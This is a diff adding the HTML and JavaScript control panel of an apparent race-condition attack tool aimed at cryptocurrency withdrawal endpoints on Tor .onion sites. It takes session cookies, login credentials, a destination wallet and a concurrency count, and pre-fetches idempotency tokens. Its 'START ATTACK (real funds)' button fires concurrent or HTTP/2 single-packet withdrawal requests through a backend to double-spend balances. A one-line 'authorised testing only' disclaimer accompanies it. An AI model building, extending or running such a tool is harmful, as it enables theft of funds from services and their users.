@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Race Condition Tester – Tor .onion</title>
+    <style>
+        body { font-family: system-ui, sans-serif; background: #0d1117; color: #c9d1d9; margin: 0; padding: 20px; }
+        .container { max-width: 1400px; margin: auto; }
+        h1 { color: #58a6ff; }
+        .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; }
+        .card { background: #161b22; padding: 20px; border-radius: 12px; border: 1px solid #30363d; }
+        label { display: block; margin-top: 12px; font-weight: bold; }
+        input, select, textarea { width: 100%; padding: 8px; margin-top: 4px; background: #0d1117; border: 1px solid #30363d; color: #c9d1d9; border-radius: 6px; }
+        button { margin-top: 20px; padding: 8px 16px; background: #238636; border: none; color: white; border-radius: 6px; cursor: pointer; font-weight: bold; }
+        button.danger { background: #da3633; }
+        button.secondary { background: #6e7681; }
+        pre { background: #0d1117; padding: 12px; border-radius: 8px; overflow-x: auto; font-size: 12px; }
+        .log-area { height: 300px; overflow-y: auto; font-family: monospace; background: #0d1117; padding: 8px; border-radius: 8px; }
+        .status { margin-top: 10px; font-weight: bold; }
+        .inline-group { display: flex; gap: 10px; align-items: center; }
+        hr { margin: 20px 0; border-color: #30363d; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <h1>🧪 Race Condition Tester (Tor .onion)</h1>
+    <p>Authorised security testing only. All traffic routed through Tor (SOCKS5 :9050).</p>
+
+    <div class="grid">
+        <!-- Left: Configuration -->
+        <div class="card">
+            <h3>⚙️ Configuration</h3>
+            <label>Target URL (withdraw endpoint)</label>
+            <input type="text" id="url" placeholder="http://...onion/api/withdraw" value="">
+
+            <label>Session Cookie (optional if using auto-login)</label>
+            <input type="text" id="cookie" placeholder="session=abc...; csrf=...">
+
+            <label>Withdrawal Address (wallet)</label>
+            <input type="text" id="address" placeholder="0x... or 1A...">
+
+            <label>Amount (currency units)</label>
+            <input type="number" id="amount" value="0.01" step="0.001">
+
+            <label>Currency</label>
+            <select id="currency"><option>ETH</option><option>BTC</option></select>
+
+            <label>Idempotency JSON field</label>
+            <input type="text" id="idempotencyField" value="idempotency_key">
+
+            <div id="ethFields">
+                <label>Gas Limit (ETH)</label>
+                <input type="number" id="gasLimit" value="21000">
+                <label>Gas Price (wei)</label>
+                <input type="text" id="gasPrice" value="50000000000">
+            </div>
+            <div id="btcFields" style="display:none;">
+                <label>Fee Rate (sat/byte)</label>
+                <input type="text" id="feeRate" value="10">
+            </div>
+
+            <label>Concurrency (requests)</label>
+            <input type="number" id="concurrency" value="20">
+
+            <label>Timeout (seconds)</label>
+            <input type="number" id="timeout" value="30">
+
+            <div class="inline-group">
+                <label><input type="checkbox" id="h2c"> H2C (cleartext HTTP/2)</label>
+                <label><input type="checkbox" id="insecure" checked> Insecure TLS</label>
+            </div>
+
+            <hr>
+            <h3>🔐 Auto‑Login & Tokens</h3>
+            <label>Login URL (optional)</label>
+            <input type="text" id="loginUrl" placeholder="http://...onion/login">
+            <label>Username</label>
+            <input type="text" id="username">
+            <label>Password</label>
+            <input type="password" id="password">
+            <button id="doLogin" class="secondary">🔑 Auto‑Login</button>
+
+            <label>Pre‑fetch idempotency token (per request)</label>
+            <button id="fetchTokenBtn" class="secondary">📥 Fetch Token</button>
+            <div id="tokenStatus"></div>
+
+            <hr>
+            <h3>🚀 Attack</h3>
+            <select id="mode">
+                <option value="single">Single‑packet (HTTP/2 multiplex)</option>
+                <option value="flood">Flood (many TCP connections)</option>
+            </select>
+            <div class="inline-group">
+                <button id="probeBtn">🔍 Probe (single request, no funds)</button>
+                <button id="attackBtn" class="danger">💸 START ATTACK (real funds)</button>
+            </div>
+            <div id="runningStatus" class="status"></div>
+        </div>
+
+        <!-- Right: Logs and Results -->
+        <div class="card">
+            <h3>📜 Activity Log</h3>
+            <div id="logArea" class="log-area"></div>
+            <button id="clearLogs" class="secondary">Clear Logs</button>
+
+            <h3>📊 Last Result</h3>
+            <pre id="resultArea">No results yet.</pre>
+            <button id="downloadResult">⬇️ Download JSON</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    let logLines = [];
+    let currentResult = null;
+
+    function addLog(msg) {
+        const timestamp = new Date().toLocaleTimeString();
+        const line = `[${timestamp}] ${msg}`;
+        logLines.push(line);
+        const logDiv = document.getElementById('logArea');
+        logDiv.innerHTML = logLines.join('<br>');
+        logDiv.scrollTop = logDiv.scrollHeight;
+        // also keep on server
+        fetch('/api/logs').catch(e=>console.log);
+    }
+
+    async function fetchLogs() {
+        try {
+            const res = await fetch('/api/logs');
+            const logs = await res.json();
+            logLines = logs;
+            const logDiv = document.getElementById('logArea');
+            logDiv.innerHTML = logLines.join('<br>');
+            logDiv.scrollTop = logDiv.scrollHeight;
+        } catch(e) {}
+    }
+    setInterval(fetchLogs, 2000);
+
+    function getParams() {
+        const currency = document.getElementById('currency').value;
+        return {
+            url: document.getElementById('url').value,
+            cookie: document.getElementById('cookie').value,
+            amount: parseFloat(document.getElementById('amount').value),
+            address: document.getElementById('address').value,
+            currency: currency,
+            idempotencyField: document.getElementById('idempotencyField').value,
+            gasLimit: parseInt(document.getElementById('gasLimit').value),
+            gasPrice: document.getElementById('gasPrice').value,
+            feeRate: document.getElementById('feeRate').value,
+            concurrency: parseInt(document.getElementById('concurrency').value),
+            timeoutSec: parseInt(document.getElementById('timeout').value),
+            h2c: document.getElementById('h2c').checked,
+            insecure: document.getElementById('insecure').checked,
+            mode: document.getElementById('mode').value,
+            tokenPool: window.tokenPool || []
+        };
+    }
+
+    document.getElementById('currency').addEventListener('change', (e) => {
+        if (e.target.value === 'ETH') {
+            document.getElementById('ethFields').style.display = 'block';
+            document.getElementById('btcFields').style.display = 'none';
+        } else {
+            document.getElementById('ethFields').style.display = 'none';
+            document.getElementById('btcFields').style.display = 'block';
+        }
+    });
+
+    document.getElementById('probeBtn').onclick = async () => {
+        const params = getParams();
+        const btn = document.getElementById('probeBtn');
+        btn.disabled = true;
+        btn.innerText = 'Probing...';
+        try {
+            const res = await fetch('/api/probe', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(params)
+            });
+            const data = await res.json();
+            addLog(`Probe result: HTTP ${data.status}`);
+            document.getElementById('resultArea').innerText = JSON.stringify(data, null, 2);
+        } catch(e) {
+            addLog(`Probe error: ${e.message}`);
+        } finally {
+            btn.disabled = false;
+            btn.innerText = '🔍 Probe (single request, no funds)';
+        }
+    };
+
+    document.getElementById('attackBtn').onclick = async () => {
+        const params = getParams();
+        const btn = document.getElementById('attackBtn');
+        btn.disabled = true;
+        btn.innerText = 'Attacking...';
+        try {
+            const res = await fetch('/api/attack', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(params)
+            });
+            const data = await res.json();
+            currentResult = data;
+            document.getElementById('resultArea').innerText = JSON.stringify(data, null, 2);
+            const successCount = Array.isArray(data) ? data.filter(r => r.Success).length : 0;
+            addLog(`Attack finished. ${successCount} successes.`);
+        } catch(e) {
+            addLog(`Attack error: ${e.message}`);
+        } finally {
+            btn.disabled = false;
+            btn.innerText = '💸 START ATTACK (real funds)';
+        }
+    };
+
+    document.getElementById('doLogin').onclick = async () => {
+        const loginUrl = document.getElementById('loginUrl').value;
+        const username = document.getElementById('username').value;
+        const password = document.getElementById('password').value;
+        const insecure = document.getElementById('insecure').checked;
+        try {
+            const res = await fetch('/api/login', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({loginUrl, username, password, insecure})
+            });
+            const data = await res.json();
+            if (data.cookie) {
+                document.getElementById('cookie').value = data.cookie;
+                addLog(`Auto‑login successful, cookie set.`);
+            } else {
+                addLog(`Login failed: ${data.error}`);
+            }
+        } catch(e) {
+            addLog(`Login error: ${e.message}`);
+        }
+    };
+
+    window.tokenPool = [];
+    document.getElementById('fetchTokenBtn').onclick = async () => {
+        const url = document.getElementById('url').value;
+        const cookie = document.getElementById('cookie').value;
+        const idempotencyField = document.getElementById('idempotencyField').value;
+        const insecure = document.getElementById('insecure').checked;
+        const concurrency = parseInt(document.getElementById('concurrency').value);
+        const tokens = [];
+        for (let i = 0; i < concurrency; i++) {
+            try {
+                const res = await fetch('/api/fetch-token', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({targetUrl: url, cookie, idempotencyField, insecure})
+                });
+                const data = await res.json();
+                if (data.token) {
+                    tokens.push(data.token);
+                    addLog(`Fetched token ${i+1}/${concurrency}`);
+                } else {
+                    addLog(`Token ${i+1} failed`);
+                }
+            } catch(e) {
+                addLog(`Token fetch error: ${e.message}`);
+            }
+            await new Promise(r => setTimeout(r, 100));
+        }
+        window.tokenPool = tokens;
+        document.getElementById('tokenStatus').innerText = `Fetched ${tokens.length} tokens`;
+    };
+
+    document.getElementById('clearLogs').onclick = () => {
+        logLines = [];
+        document.getElementById('logArea').innerHTML = '';
+    };
+
+    document.getElementById('downloadResult').onclick = () => {
+        if (!currentResult) return;
+        const blob = new Blob([JSON.stringify(currentResult, null, 2)], {type: 'application/json'});
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = `race_result_${new Date().toISOString()}.json`;
+        a.click();
+        URL.revokeObjectURL(url);
+    };
+</script>
+</body>
+</html>
